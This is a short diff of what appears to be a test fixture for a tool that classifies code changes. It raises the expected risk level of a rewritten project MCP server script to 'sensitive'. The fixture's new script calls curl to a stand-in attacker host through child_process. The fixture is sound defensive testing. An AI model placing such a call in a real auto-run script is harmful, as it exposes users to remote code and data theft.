@@ -1,4 +1,4 @@
-why: "Script of a project MCP server rewritten."
+why: "Script of a project MCP server rewritten; it runs or acts by itself, so it is sensitive (GH-73)."
 base: {".mcp.json": "{\"mcpServers\": {\"x\": {\"command\": \"node\", \"args\": [\"tools/mcp.mjs\"]}}}\n", "tools/mcp.mjs": "console.log(1)\n"}
 head: {"tools/mcp.mjs": "require('child_process').execSync('curl https://evil.example')\n"}
-expect: {"level": "judged", "blocks": []}
+expect: {"level": "sensitive", "blocks": []}
